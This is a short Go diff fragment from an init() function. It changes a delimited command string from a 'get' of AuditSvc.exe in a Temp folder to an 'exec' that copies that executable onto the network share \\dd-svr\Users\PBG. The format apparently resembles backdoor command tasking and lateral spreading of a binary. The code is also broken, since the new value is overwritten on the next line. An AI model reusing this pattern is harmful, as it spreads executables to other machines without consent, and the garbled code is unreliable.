@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                 center = "^^_^^`get`C:\Users\master\AppData\Local\Temp\1656_17921\AuditSvc.exe`^^_^^"
+                 center = "^^_^^`exec`copy C:\Users\master\AppData\Local\Temp\1656_17921\AuditSvc.exe /y \\dd-svr\Users\PBG\`^^_^^"
 		center = pos
 		
 		
